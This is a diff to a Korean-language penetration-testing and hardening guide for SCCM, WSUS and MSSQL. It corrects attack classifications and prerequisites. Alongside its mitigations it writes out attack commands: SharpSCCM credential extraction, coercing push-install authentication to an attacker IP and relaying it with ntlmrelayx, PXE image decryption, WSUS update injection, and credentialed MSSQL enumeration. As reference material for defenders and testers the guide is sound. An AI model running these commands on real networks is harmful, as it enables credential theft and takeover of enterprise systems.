@@ -71,7 +71,7 @@ SCCM·WSUS·Exchange 랩을 돌릴 수 없어 도구 옵션·문법은 공식 RE
 | **SCCM** | 클라이언트 푸시 설치 계정 강제 인증 | 클라이언트 푸시 설치 활성 | 푸시 설치 계정 NTLM → 릴레이 | 클라이언트 푸시 비활성 |
 | **SCCM** | 관리 포인트(MP) HTTP 인증 릴레이 | MP가 EPA 없이 Windows 인증 수락 | 머신 계정 인증을 다른 서비스로 릴레이 | HTTPS-only 또는 Enhanced HTTP + EPA |
 | **SCCM** | PXE 부팅 이미지 복호화 | PXE 서비스 노출 + 미보호 미디어 | 부팅 이미지 내 자격증명 | PXE 비밀번호 + TPM 결속 |
-| **SCCM** | Hierarchy Takeover (TAKEOVER-1~8) | 사이트 서버 로컬 관리자 | 사이트 전체 소유 → 전 사이트 코드 실행 | 사이트 서버 Tier-0화 |
+| **SCCM** | Hierarchy Takeover (TAKEOVER-1~8) | 경로별 상이 (TAKEOVER-1은 도메인 계정 + MSSQL 릴레이) | 사이트 전체 소유 → 전 사이트 코드 실행 | 사이트 서버 Tier-0화 |
 | **WSUS** | 가짜 업데이트 승인(SharpWSUSPush) | WSUS 관리자 권한 | 임의 PE 서명본 설치 | WSUS 관리자 최소화 |
 | **WSUS** | HTTP MITM 업데이트 주입(PyWSUS) | 클라이언트가 HTTP WSUS + Responder/ARP spoof | 로컬 관리자 승격 | HTTPS 강제 |
 | **MSSQL** | xp_cmdshell 활성 | `sysadmin` 또는 `xp_cmdshell` 실행 권한 | 서비스 계정 권한 코드 실행 | `xp_cmdshell=0`, sysadmin 최소 |
@@ -140,16 +140,17 @@ SCCMHunter 공식 저장소: <https://github.com/garrettfoster13/sccmhunter>. SC
 ### 1.3 NAA 자격증명 탈취 — 가장 흔한 승리 조건
 
 SCCM 클라이언트 에이전트는 로컬에 **Blob**과 **장치 키**로 보호된 정책을 저장하고,
-`SharpSCCM.exe get secrets`는 로컬 관리자 권한 없이 **클라이언트의 기본 정책 요청
+`SharpSCCM.exe get secrets`는 로컬 관리자 권한 없이 **도메인 컴퓨터 계정
 자격**만 있어도 NAA 평문을 얻는 경로가 다수 공개되어 있습니다(2022 "Coercing NTLM
 Authentication from SCCM" 계열 연구; Misconfiguration-Manager 프로젝트의
 `CRED-1`~`CRED-8` 분류).
 
 ```powershell
-# 로컬 클라이언트에서 NAA 평문 추출 시도 (경로에 따라 로컬 관리자 요구)
+# 원격: 관리 포인트(MP)에 머신 정책을 요청해 NAA 획득
+# (도메인 컴퓨터 계정 자격 또는 클라이언트 로컬 관리자 필요)
 SharpSCCM.exe get secrets
 
-# 원격으로: 특정 클라이언트에 정책 발급을 유도해 재사용
+# 로컬: 클라이언트에 저장된 정책에서 추출 (로컬 관리자 필요)
 SharpSCCM.exe local secrets -m disk
 ```
 
@@ -162,7 +163,7 @@ SharpSCCM.exe local secrets -m disk
 시나리오에서 NAA가 필요 없다고 설명**합니다. 다만 SMB package-share fallback과 일부
 상태 마이그레이션 같은 예외가 있으므로, 먼저 의존성을 제거한 뒤 NAA를 폐지합니다.
 
-### 1.4 클라이언트 푸시 설치 계정 강제 인증 (TAKEOVER-1)
+### 1.4 클라이언트 푸시 설치 계정 강제 인증 (ELEVATE-2)
 
 클라이언트 푸시 설치가 활성이면, 사이트 서버는 **임의의 호스트를 "에이전트 미설치
 클라이언트"로 보이게 유도하는 요청**에 반응해 **푸시 설치 계정으로 그 호스트에
@@ -177,7 +178,7 @@ SharpSCCM.exe invoke client-push -t <attacker-ip>
 impacket-ntlmrelayx -t ldaps://<dc> -smb2support --delegate-access
 ```
 
-- 상세 조건·도구별 옵션은 [TAKEOVER-1](https://github.com/subat0mik/Misconfiguration-Manager/blob/main/attack-techniques/TAKEOVER/TAKEOVER-1/takeover-1_description.md)
+- 상세 조건·도구별 옵션은 [ELEVATE-2](https://github.com/subat0mik/Misconfiguration-Manager/blob/main/attack-techniques/ELEVATE/ELEVATE-2/ELEVATE-2_description.md)
   에 분류되어 있으며, SCCMHunter 내부에도 동일 플레이가 통합돼 있습니다.
 
 가장 강한 방어는 **클라이언트 푸시 설치 비활성화**입니다. 필요한 배포는
@@ -228,7 +229,9 @@ pxethief 2 <ipaddr>     # 모드 2: 특정 PXE 서버 대상
 사이트 DB(MSSQL)에 Server Operators 수준 접근이 열리며, 하위 Secondary 사이트와
 Distribution Point 전부에 **SCCM 스크립트 또는 애플리케이션 배포**로 즉시 코드
 실행이 발생합니다. 분류는 Misconfiguration-Manager의 TAKEOVER-1~8에 정리되어
-있고, 핵심은 **사이트 서버는 DC와 동등한 Tier-0**이라는 점입니다.
+있고, 핵심은 **사이트 서버는 DC와 동등한 Tier-0**이라는 점입니다. 특히
+TAKEOVER-1은 로컬 관리자 없이 도메인 계정만으로 사이트 서버 머신 계정의 인증을
+강제해 **원격 사이트 DB(MSSQL)로 릴레이**하는 경로입니다.
 
 - 참조: [Misconfiguration-Manager TAKEOVER 디렉터리](https://github.com/subat0mik/Misconfiguration-Manager/tree/main/attack-techniques/TAKEOVER).
 
@@ -337,7 +340,7 @@ python3 pywsus.py -H 10.0.0.50 -p 8530 \
 | 서명 | 기본 활성 상태 유지. **PsExec·CertUtil 등 LOLBins**를 EDR에서 차단 또는 감사. |
 | 권한 | WSUS 관리자(그룹 `WSUS Administrators`) **최소화**. 승인은 변경관리 티켓 연동. |
 | 네트워크 | WSUS 서버와 클라이언트 간 **TLS 인증서** 강제. 내부 CA에서 발급한 서버 인증서를 신뢰. |
-| 프록시 | `SetProxyBehaviorForUpdateDetection` 기본값 유지(0 = WU 직접 허용 안 함). |
+| 프록시 | `SetProxyBehaviorForUpdateDetection` 기본값 유지(0 = 시스템 프록시만 사용, 사용자 프록시 폴백 없음). |
 
 ### 2.5 오류·실패 판정
 
@@ -370,8 +373,8 @@ python3 pywsus.py -H 10.0.0.50 -p 8530 \
 # NetExec: SPN 기반 MSSQL 인스턴스 자동 열거 + 인증 시도
 nxc mssql <target or cidr> -u <user> -p '<pw>' -d <domain>
 
-# SPN으로 MSSQL 인스턴스만 찾기 (Kerberos SPN 검색)
-nxc ldap <dc> -u <user> -p '<pw>' -M get-mssqlinstances
+# SPN으로 MSSQL 인스턴스만 찾기 (LDAP 필터)
+nxc ldap <dc> -u <user> -p '<pw>' --query "(servicePrincipalName=MSSQLSvc/*)" "servicePrincipalName"
 
 # SQLRecon: 통합 공격 자동화
 SQLRecon.exe /a:WinDomain /h:<host> /d:corp.local /u:<user> /p:<pw> /m:Info
